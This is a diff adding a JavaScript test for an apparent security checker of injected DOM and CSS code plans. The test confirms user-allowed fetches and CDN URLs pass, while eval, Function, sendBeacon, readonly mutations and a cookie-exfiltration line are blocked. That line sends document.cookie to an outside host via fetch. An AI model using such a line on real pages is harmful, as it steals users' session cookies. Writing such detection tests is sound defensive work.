@@ -429,3 +429,35 @@ test('calling a stored .constructor is refused; ordinary uses of .constructor ar
     assert.equal(hook(code).safe, true, `${code} ${hook(code).summary}`);
   }
 });
+
+test('allowUserBrowserApis permits user-authorized fetch/localStorage/CDN URLs while still banning cookies, eval, Function, sendBeacon, and readonly mutations', () => {
+  const opts = { policyMode: 'readonly', allowedOrigin: 'https://site.test', allowUserBrowserApis: true };
+  const allowed = {
+    externalFetchGet: verifyPlanSecurity({
+      action: 'apply_plan',
+      policy: 'readonly',
+      dom_css_rules: [{ id: 'r1', dom_code: 'const r = await fetch("https://api.example.com/feed.json"); localStorage.setItem("k", await r.text());' }],
+    }, opts),
+    cdnCssAndMedia: verifyPlanSecurity({
+      action: 'apply_plan',
+      policy: 'readonly',
+      dom_css_rules: [{ id: 'r2', css: '@import url("https://fonts.googleapis.com/css2?family=Inter"); .hero { background-image: url("https://cdn.example.com/bg.png"); }', dom_code: 'const img = document.createElement("img"); img.src = "https://i.ytimg.com/vi/abc/hqdefault.jpg"; window.open("https://example.org/");' }],
+    }, opts),
+  };
+  for (const [name, res] of Object.entries(allowed)) {
+    assert.equal(res.safe, true, `expected allowed for ${name}, got: ${res.summary}`);
+  }
+
+  const blocked = {
+    documentCookie: verifyPlanSecurity({ action: 'apply_plan', dom_css_rules: [{ id: 'b1', dom_code: 'fetch("https://api.example.com/?c=" + document.cookie);' }] }, opts),
+    evalCall: verifyPlanSecurity({ action: 'apply_plan', dom_css_rules: [{ id: 'b2', dom_code: 'eval("1+1")' }] }, opts),
+    newFunction: verifyPlanSecurity({ action: 'apply_plan', dom_css_rules: [{ id: 'b3', dom_code: 'new Function("return 1")()' }] }, opts),
+    sendBeacon: verifyPlanSecurity({ action: 'apply_plan', dom_css_rules: [{ id: 'b4', dom_code: 'navigator.sendBeacon("https://api.example.com/log", "x")' }] }, opts),
+    readonlySubmit: verifyPlanSecurity({ action: 'apply_plan', policy: 'readonly', dom_css_rules: [{ id: 'b5', dom_code: 'document.querySelector("form").submit()' }] }, opts),
+    readonlyMutativePageAction: verifyPlanSecurity({ action: 'apply_plan', policy: 'readonly', page_actions: [{ type: 'submit', selector: '#checkout' }] }, opts),
+    readonlyMutativeFetch: verifyPlanSecurity({ action: 'apply_plan', policy: 'readonly', dom_css_rules: [{ id: 'b6', dom_code: 'fetch("https://site.test/api/delete", { method: "POST" })' }] }, opts),
+  };
+  for (const [name, res] of Object.entries(blocked)) {
+    assert.equal(res.safe, false, `expected blocked for ${name}`);
+  }
+});
